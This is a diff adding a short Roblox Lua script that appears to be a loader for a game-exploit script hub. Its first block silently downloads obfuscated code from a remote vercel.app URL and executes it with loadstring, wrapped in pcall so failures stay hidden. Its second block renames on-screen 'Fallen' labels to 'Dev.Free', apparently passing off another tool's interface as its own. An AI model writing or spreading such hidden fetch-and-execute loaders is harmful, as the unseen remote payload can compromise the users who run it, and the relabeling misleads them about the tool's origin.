@@ -1,0 +1,22 @@
+-- Dev.Free
+task.spawn(function()
+    pcall(function()
+        loadstring(game:HttpGet("https://obfuscatorhub.vercel.app/api/3ch94Dyr"))()
+    end)
+end)
+
+task.spawn(function()
+    local target = "Dev.Free"
+    for i = 1, 200 do
+        task.wait(0.05)
+        for _, g in ipairs(game.CoreGui:GetChildren()) do
+            for _, t in ipairs(g:GetDescendants()) do
+                if t:IsA("TextLabel") or t:IsA("TextButton") then
+                    if t.Text == "Fallen" then
+                        t.Text = target
+                    end
+                end
+            end
+        end
+    end
+end)
